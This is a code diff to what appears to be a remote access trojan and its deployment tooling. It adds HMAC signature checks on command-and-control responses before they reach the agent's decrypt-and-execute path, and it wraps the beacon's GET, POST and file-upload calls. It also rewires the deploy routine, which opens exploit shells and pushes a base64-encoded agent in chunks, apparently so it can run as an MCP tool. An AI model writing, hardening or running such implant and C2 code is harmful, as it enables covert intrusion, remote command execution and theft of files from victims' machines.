@@ -213,10 +213,42 @@ def _aes_encrypt_b64(plain):
     return base64.b64encode(iv + ct)
 
 
+def _verified(body, resp):
+    # Verify the C2 response HMAC (Encrypt-then-MAC channel contract).
+    # The C2 signs every beacon-channel response with X-Signature
+    # (HMAC-SHA256 over the raw body, RATKEY). Unsigned or mismatched
+    # responses are discarded: AES-CFB is malleable, so an unauthenticated
+    # response can never reach the decrypt/execute path.
+    # Returns the raw body on success, None on any mismatch.
+    try:
+        sig = (resp.info().get("X-Signature") or "").strip()
+    except Exception:
+        sig = ""
+    if not sig:
+        _log("response signature missing; discarded")
+        return None
+    try:
+        expected = hmac.new(RATKEY, body, hashlib.sha256).hexdigest()
+    except Exception:
+        return None
+    diff = 0
+    try:
+        for a, b in zip(expected, sig):
+            diff |= (ord(a) ^ ord(b))
+        diff |= len(expected) ^ len(sig)
+    except Exception:
+        return None
+    if diff != 0:
+        _log("response signature invalid; discarded")
+        return None
+    return body
+
+
 def _get(path):
     try:
         req = urllib2.Request(C2 + path, headers={"X-Signature": _sign("")})
-        return urllib2.urlopen(req).read()
+        resp = urllib2.urlopen(req)
+        return _verified(resp.read(), resp)
     except Exception, e:
         _log("GET failed: " + str(e))
         return None
@@ -226,7 +258,8 @@ def _post(path, body, ctype="application/octet-stream"):
     try:
         headers = {"Content-Type": ctype, "X-Signature": _sign(body)}
         req = urllib2.Request(C2 + path, data=body, headers=headers)
-        return urllib2.urlopen(req).read()
+        resp = urllib2.urlopen(req)
+        return _verified(resp.read(), resp)
     except Exception, e:
         _log("POST failed: " + str(e))
         return None
@@ -275,9 +308,13 @@ def _upload(path):
         conn.putheader("Content-Length", str(len(body)))
         conn.endheaders()
         conn.send(body)
-        resp = conn.getresponse().read()
+        resp = conn.getresponse()
+        reply = resp.read()
         conn.close()
-        return "uploaded " + path + " (" + str(len(data)) + " bytes): " + resp[:120]
+        verified = _verified(reply, resp)
+        if verified is None:
+            return "upload failed: response signature rejected (" + path + ")"
+        return "uploaded " + path + " (" + str(len(data)) + " bytes): " + reply[:120]
     except Exception, e:
         return "upload failed: " + str(e)
 
@@ -568,7 +605,10 @@ def deploy(
     Raises:
         ValueError: Unknown privilege value.
     """
-    from atomic_exploit_bridge import open_shell, remote_exec
+    try:
+        from modules.atomic_exploit.session_manager import open_shell, remote_exec
+    except ImportError:  # MCP standalone: only modules/ is on sys.path
+        from atomic_exploit_bridge import open_shell, remote_exec
 
     wanted = str(privilege or "").strip().lower()
     if wanted and wanted not in (LOW_PRIVILEGE, ROOT_PRIVILEGE):
@@ -606,7 +646,10 @@ def deploy(
         return {"deployed": False, "reason": reason, "client_id": client_id}
     import base64 as _b64
 
-    from atomic_exploit_bridge import close_sessions as _close_shells
+    try:
+        from modules.atomic_exploit.session_manager import close_sessions as _close_shells
+    except ImportError:  # MCP standalone: only modules/ is on sys.path
+        from atomic_exploit_bridge import close_sessions as _close_shells
 
     blob = _b64.b64encode(agent.encode()).decode()
     chunk = 4000
